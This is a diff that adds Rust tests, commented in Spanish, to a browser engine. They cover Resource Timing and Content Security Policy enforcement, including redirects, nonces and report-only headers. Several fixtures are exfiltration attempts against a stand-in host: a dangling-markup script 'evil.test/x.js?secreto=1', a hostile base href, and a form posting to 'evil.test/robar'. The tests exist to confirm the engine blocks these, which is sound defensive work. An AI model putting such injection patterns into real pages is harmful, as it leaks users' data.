@@ -188,6 +188,50 @@ fn fetch_and_xhr_go_through_the_host() {
     assert_eq!(t.host.states.last(), Some(&LoadState::Complete));
 }
 
+/// Resource Timing a traves del motor: las peticiones de `fetch()` y `XMLHttpRequest` tienen su
+/// entrada con los tiempos y tamanos que da el navegador; las que fallan, una opaca.
+#[test]
+fn fetch_and_xhr_have_resource_timing_entries() {
+    let mut t = Test::scripted();
+    t.resource("https://example.test/api/datos", "application/json", r#"{"n": 7}"#);
+    t.load("<!DOCTYPE html><script>
+        fetch('/api/datos').then(r => r.text()).then(() => { window.fin = (window.fin || 0) + 1; });
+        fetch('/api/no').catch(() => { window.fin = (window.fin || 0) + 1; });
+        var x = new XMLHttpRequest(); x.open('GET', '/api/datos'); x.onload = () => { window.enLoad = performance.getEntriesByName(x.responseURL || 'https://example.test/api/datos').length; window.fin = (window.fin || 0) + 1; }; x.send();</script>");
+    t.settle();
+    assert_eq!(t.js("fin"), "3");
+    assert_eq!(t.js("enLoad"), "2", "en `load` del XHR ya esta su entrada");
+    let r = t.js("performance.getEntriesByType('resource').map(e => [e.initiatorType, e.name.split('/').pop(), e.nextHopProtocol, e.transferSize, e.decodedBodySize, e.responseStatus, e.responseEnd >= e.responseStart && e.responseStart >= e.fetchStart && e.fetchStart >= e.startTime].join(' ')).sort().join('|')");
+    // La que fallo es opaca: sin `responseStart` (0) y sin tamanos.
+    assert_eq!(r, "fetch datos http/1.1 308 8 200 true|fetch no  0 0 0 false|xmlhttprequest datos http/1.1 308 8 200 true");
+}
+
+/// Resource Timing de lo que pide el motor (imagenes, hojas) y de los scripts, y en los workers
+/// (con sus propios tiempos, en su linea de tiempo). Una imagen repetida da una sola entrada.
+#[test]
+fn loader_and_worker_resource_timing() {
+    let mut t = Test::scripted();
+    t.resource("https://example.test/a.png", "image/png", b"x");
+    t.resource("https://example.test/e.css", "text/css", "p { color: red }");
+    t.resource("https://example.test/s.js", "text/javascript", "window.cargado = 1;");
+    t.resource("https://example.test/api/datos", "application/json", "{}");
+    t.load("<!DOCTYPE html><link rel=stylesheet href=/e.css><img src=/a.png><img src=/a.png><script src=/s.js></script><script>
+        const w = new Worker(URL.createObjectURL(new Blob([`fetch('https://example.test/api/datos').then(r => r.text()).then(() =>
+          postMessage(performance.getEntriesByType('resource').map(e => e.initiatorType + ' ' + e.nextHopProtocol + ' ' + (e.requestStart >= e.fetchStart)).join()))`])));
+        w.onmessage = e => { window.enWorker = e.data; };</script>");
+    // El worker va en su hilo: se espera a su mensaje (el plazo solo es un tope).
+    let end = std::time::Instant::now() + std::time::Duration::from_secs(60);
+    while t.js("String(window.enWorker)") == "undefined" && std::time::Instant::now() < end {
+        t.settle();
+        t.tick(0);
+        std::thread::sleep(std::time::Duration::from_millis(5));
+    }
+    assert_eq!(t.js("enWorker"), "fetch http/1.1 true");
+    let r =
+        t.js("performance.getEntriesByType('resource').map(e => e.initiatorType + ' ' + e.name.split('/').pop() + ' ' + e.nextHopProtocol).sort().join('|')");
+    assert_eq!(r, "img a.png http/1.1|link e.css http/1.1|script s.js http/1.1");
+}
+
 #[test]
 fn forms_validated_by_script() {
     let mut t = Test::scripted();
@@ -393,6 +437,175 @@ fn content_security_policy_restricts_scripts() {
     let mut t = Test::scripted();
     t.load("<!DOCTYPE html><head><script>console.log('antes')</script><meta http-equiv=Content-Security-Policy content=\"script-src 'none'\"></head><script>console.log('despues')</script>");
     assert_eq!(t.logs(), ["antes"]);
+}
+
+/// El motor conoce la CSP del documento tambien sin JavaScript (cabeceras y `<meta>`), para lo
+/// que pide el mismo; las de solo aviso (`Content-Security-Policy-Report-Only`) avisan y no
+/// bloquean. Con scripts, el aviso es `securitypolicyviolation`.
+#[test]
+fn csp_applies_without_scripts_and_report_only_never_blocks() {
+    const IMG: &[&str] = &["img-src", "default-src"];
+    // Sin JavaScript: la de `<meta>` vale; la de solo aviso, no bloquea.
+    let mut t = Test::new();
+    t.headers = vec![("Content-Security-Policy-Report-Only".into(), "img-src 'none'".into())];
+    t.load("<!DOCTYPE html><head><meta http-equiv=Content-Security-Policy content=\"img-src https://ok.test\"></head><p>x</p>");
+    assert!(t.page.csp_allows(&mut t.host, "img-src", IMG, "https://ok.test/a.png"));
+    assert!(!t.page.csp_allows(&mut t.host, "img-src", IMG, "https://otro.test/b.png"));
+    let errs = t.errors().join("\n");
+    assert!(errs.contains("Refused to load 'https://otro.test/b.png'") && errs.contains("[Report Only] Refused to load 'https://ok.test/a.png'"), "{errs}");
+    // Solo de aviso: nunca bloquea.
+    let mut t = Test::new();
+    t.headers = vec![("Content-Security-Policy-Report-Only".into(), "img-src 'none'".into())];
+    t.load("<!DOCTYPE html><p>x</p>");
+    assert!(t.page.csp_allows(&mut t.host, "img-src", IMG, "https://otro.test/b.png"));
+    // Con scripts, el aviso llega a la pagina con su disposicion.
+    let mut t = Test::scripted();
+    t.headers = vec![("Content-Security-Policy".into(), "img-src 'self'".into()), ("Content-Security-Policy-Report-Only".into(), "img-src 'none'".into())];
+    t.load("<!DOCTYPE html><script>addEventListener('securitypolicyviolation', e => console.log(e.disposition + ' ' + e.violatedDirective + ' ' + e.blockedURI))</script>");
+    assert!(!t.page.csp_allows(&mut t.host, "img-src", IMG, "https://otro.test/b.png"));
+    t.tick(10);
+    let mut logs = t.logs();
+    logs.sort_unstable();
+    assert_eq!(logs, ["enforce img-src https://otro.test/b.png", "report img-src https://otro.test/b.png"]);
+}
+
+/// Un script adelantado mientras el parser espera lleva su `script-src` (aqui de un `<meta>`)
+/// para las redirecciones, y si una redireccion lo lleva a donde la politica no deja, el
+/// elemento que lo adopta no lo ejecuta: la ventana comprueba la URL final y avisa.
+#[test]
+fn preloaded_script_redirected_to_a_blocked_origin_does_not_run() {
+    let mut t = Test::scripted();
+    t.resource("https://example.test/dir/a.js", "text/javascript", "console.log('a')");
+    t.resource("https://evil.test/b.js", "text/javascript", "console.log('malo')");
+    t.host.redirects.insert("https://ok.test/b.js".into(), "https://evil.test/b.js".into());
+    t.load(
+        "<!DOCTYPE html><head><meta http-equiv=Content-Security-Policy content=\"script-src 'self' https://ok.test 'unsafe-inline'\"></head>\
+         <script>addEventListener('securitypolicyviolation', e => console.log('csp ' + e.violatedDirective + ' ' + e.blockedURI))</script>\
+         <script src=a.js></script><script src=https://ok.test/b.js onerror=\"console.log('error b')\"></script>",
+    );
+    // El adelantado salio con su lista (del `<meta>`).
+    let lists: Vec<_> = t.host.requests.iter().filter(|r| r.1.url == "https://ok.test/b.js").map(|r| t.host.csp_src.get(&r.0).cloned()).collect();
+    assert!(!lists.is_empty() && lists.iter().all(|l| l.as_ref().is_some_and(|l| l.iter().any(|x| x.iter().any(|s| s == "https://ok.test")))), "{lists:?}");
+    // Una sola peticion: el elemento adopto la precarga, que el navegador corto con sus listas (la
+    // respuesta es opaca: la ventana no ve la URL final).
+    assert_eq!(lists.len(), 1, "{lists:?}");
+    let logs = t.logs();
+    assert!(logs.contains(&"a") && !logs.contains(&"malo"), "{logs:?}");
+    assert!(logs.contains(&"csp script-src-elem https://evil.test") && logs.contains(&"error b"), "{logs:?}");
+}
+
+/// Con `script-src 'nonce-n' https://ok.test`, un script sin nonce se adelanta con las mismas
+/// listas que llevaria su elemento (el escaner conoce su nonce), el elemento adopta la
+/// precarga y el navegador corta la redireccion a evil.test. Si la precarga no hubiera salido
+/// con esas listas, el elemento no la adoptaria y la pediria de nuevo con las suyas (ver
+/// `Doc::adopt`). La respuesta es opaca: la ventana no ve la URL final.
+#[test]
+fn preload_without_the_elements_lists_is_not_adopted() {
+    let mut t = Test::scripted();
+    t.headers = vec![("Content-Security-Policy".into(), "script-src 'nonce-n' https://ok.test".into())];
+    t.resource("https://example.test/dir/a.js", "text/javascript", "console.log('a')");
+    t.resource("https://evil.test/x.js", "text/javascript", "console.log('malo')");
+    t.host.redirects.insert("https://ok.test/redir".into(), "https://evil.test/x.js".into());
+    t.load(
+        "<!DOCTYPE html><script nonce=n>addEventListener('securitypolicyviolation', e => console.log('csp ' + e.violatedDirective + ' ' + e.blockedURI));\
+         document.addEventListener('error', e => console.log('error'), true)</script>\
+         <script nonce=n src=a.js></script><script src=https://ok.test/redir></script>",
+    );
+    let asked: Vec<_> = t.host.requests.iter().filter(|r| r.1.url == "https://ok.test/redir").map(|r| t.host.csp_src.get(&r.0).cloned()).collect();
+    // Una sola peticion, la precarga con las listas del elemento, que este adopto.
+    assert_eq!(asked.len(), 1, "{asked:?}");
+    assert!(asked.iter().any(|l| l.as_ref().is_some_and(|l| l.iter().any(|x| x.iter().any(|s| s == "https://ok.test")))), "{asked:?}");
+    let logs = t.logs();
+    assert!(logs.contains(&"a") && !logs.contains(&"malo"), "{logs:?}");
+    assert!(logs.contains(&"csp script-src-elem https://evil.test") && logs.contains(&"error"), "{logs:?}");
+}
+
+/// Un script inyectado sin nonce (marcado colgante) que la CSP negaria no se adelanta mientras
+/// el parser espera: ni con nonces ni con `'strict-dynamic'` sale ninguna peticion a evil.test.
+/// Los que si valdrian (con su nonce) se siguen adelantando, con las listas de su elemento.
+#[test]
+fn directo_evil() {
+    for policy in ["script-src 'nonce-n' https://ok.test", "script-src 'nonce-n' 'strict-dynamic'"] {
+        let mut t = Test::scripted();
+        t.headers = vec![("Content-Security-Policy".into(), policy.into())];
+        t.resource("https://example.test/dir/a.js", "text/javascript", "console.log('a')");
+        t.resource("https://ok.test/b.js", "text/javascript", "console.log('b')");
+        t.load(
+            "<!DOCTYPE html><script nonce=n src=a.js></script>\
+             <script src=\"https://evil.test/x.js?secreto=1\"></script><script nonce=n src=https://ok.test/b.js></script>",
+        );
+        let evil: Vec<_> = t.host.requests.iter().filter(|r| r.1.url.starts_with("https://evil.test")).map(|r| r.1.url.clone()).collect();
+        assert!(evil.is_empty(), "{policy}: {evil:?}");
+        // El de nonce se adelanto una sola vez (el elemento adopto la precarga) y se ejecuto.
+        assert_eq!(t.host.requests.iter().filter(|r| r.1.url == "https://ok.test/b.js").count(), 1, "{policy}");
+        assert_eq!(t.logs(), ["a", "b"], "{policy}");
+    }
+}
+
+/// Un `<meta>` CSP que aparece despues del script que bloquea al parser ya rige lo que el
+/// escaner adelanta: un script inyectado detras no se pide (exfiltracion por marcado colgante).
+#[test]
+fn late_meta_csp_applies_to_preloads() {
+    let mut t = Test::scripted();
+    t.resource("https://example.test/dir/a.js", "text/javascript", "console.log('a')");
+    t.load(
+        "<!DOCTYPE html><head><script src=a.js></script><meta http-equiv=Content-Security-Policy content=\"script-src 'self'\">\
+         <script src=\"https://evil.test/x.js?secreto=1\"></script></head>",
+    );
+    let evil: Vec<_> = t.host.requests.iter().filter(|r| r.1.url.starts_with("https://evil.test")).map(|r| r.1.url.clone()).collect();
+    assert!(evil.is_empty(), "{evil:?}");
+    assert_eq!(t.logs(), ["a"]);
+}
+
+/// Una cabecera de solo aviso con el mismo texto que el `<meta>` tardio no lo tapa: el script
+/// inyectado tampoco se adelanta.
+#[test]
+fn report_only_header_does_not_hide_a_late_meta() {
+    let mut t = Test::scripted();
+    t.headers = vec![("Content-Security-Policy-Report-Only".into(), "script-src 'self'".into())];
+    t.resource("https://example.test/dir/a.js", "text/javascript", "console.log('a')");
+    t.load(
+        "<!DOCTYPE html><head><script src=a.js></script><meta http-equiv=Content-Security-Policy content=\"script-src 'self'\">\
+         <script src=\"https://evil.test/x.js?secreto=1\"></script></head>",
+    );
+    let evil: Vec<_> = t.host.requests.iter().filter(|r| r.1.url.starts_with("https://evil.test")).map(|r| r.1.url.clone()).collect();
+    assert!(evil.is_empty(), "{evil:?}");
+    assert_eq!(t.logs(), ["a"]);
+}
+
+/// `base-uri` (sin respaldo de `default-src`), tambien sin JavaScript: un `<base>` negado no
+/// cambia la URL base y se avisa.
+#[test]
+fn base_uri_is_enforced() {
+    for scripted in [false, true] {
+        let mut t = if scripted { Test::scripted() } else { Test::new() };
+        t.headers = vec![("Content-Security-Policy".into(), "base-uri 'self'; default-src *".into())];
+        t.load("<!DOCTYPE html><head><base href=\"https://evil.test/\"></head><img src=x.png>");
+        let imgs: Vec<_> = t.host.requests.iter().map(|r| r.1.url.clone()).filter(|u| u.ends_with("x.png")).collect();
+        assert_eq!(imgs, ["https://example.test/dir/x.png"], "scripted {scripted}");
+        assert!(t.errors().iter().any(|e| e.contains("base-uri")), "{:?}", t.errors());
+    }
+    // Permitido, si cambia.
+    let mut t = Test::new();
+    t.headers = vec![("Content-Security-Policy".into(), "base-uri https://ok.test".into())];
+    t.load("<!DOCTYPE html><head><base href=\"https://ok.test/\"></head><img src=x.png>");
+    assert!(t.host.requests.iter().any(|r| r.1.url == "https://ok.test/x.png"));
+}
+
+/// `form-action`, tambien sin JavaScript: el envio a un destino negado no navega.
+#[test]
+fn form_action_is_enforced_without_scripts() {
+    for (action, sent) in [("https://evil.test/robar", false), ("https://example.test/ok", true)] {
+        let mut t = Test::new();
+        t.headers = vec![("Content-Security-Policy".into(), "form-action 'self'".into())];
+        t.load(&format!("<!DOCTYPE html><form action=\"{action}\" method=post><input name=a value=1><button id=b>enviar</button></form>"));
+        t.click_on("b");
+        let navs: Vec<_> = t.host.navigations.iter().map(|n| (n.url.clone(), n.form)).collect();
+        assert_eq!(!navs.is_empty(), sent, "{action}: {navs:?}");
+        if sent {
+            assert!(navs.iter().all(|n| n.1), "marcado como formulario: {navs:?}");
+        }
+    }
 }
 
 #[test]
